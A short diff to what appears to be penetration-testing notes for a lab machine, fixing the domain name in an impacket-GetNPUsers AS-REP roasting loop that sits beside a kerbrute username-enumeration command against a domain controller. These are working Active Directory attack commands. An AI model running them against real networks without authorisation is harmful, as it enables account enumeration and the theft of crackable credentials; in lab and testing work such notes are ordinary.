@@ -30,5 +30,5 @@ if clock skew too great → ntpdate 10.10.10.179
 
 `/home/kali/go/bin/kerbrute userenum -d domain.com /usr/share/seclists/Usernames/xato-net-10-million-usernames.txt --dc 10.10.10.179`
 
-`for user in $(cat users); do impacket-GetNPUsers -no-pass -dc-ip 10.10.10.179 domain/${user} | grep -v Impacket; done`
+`for user in $(cat users); do impacket-GetNPUsers -no-pass -dc-ip 10.10.10.179 domain.com/${user} | grep -v Impacket; done`
 
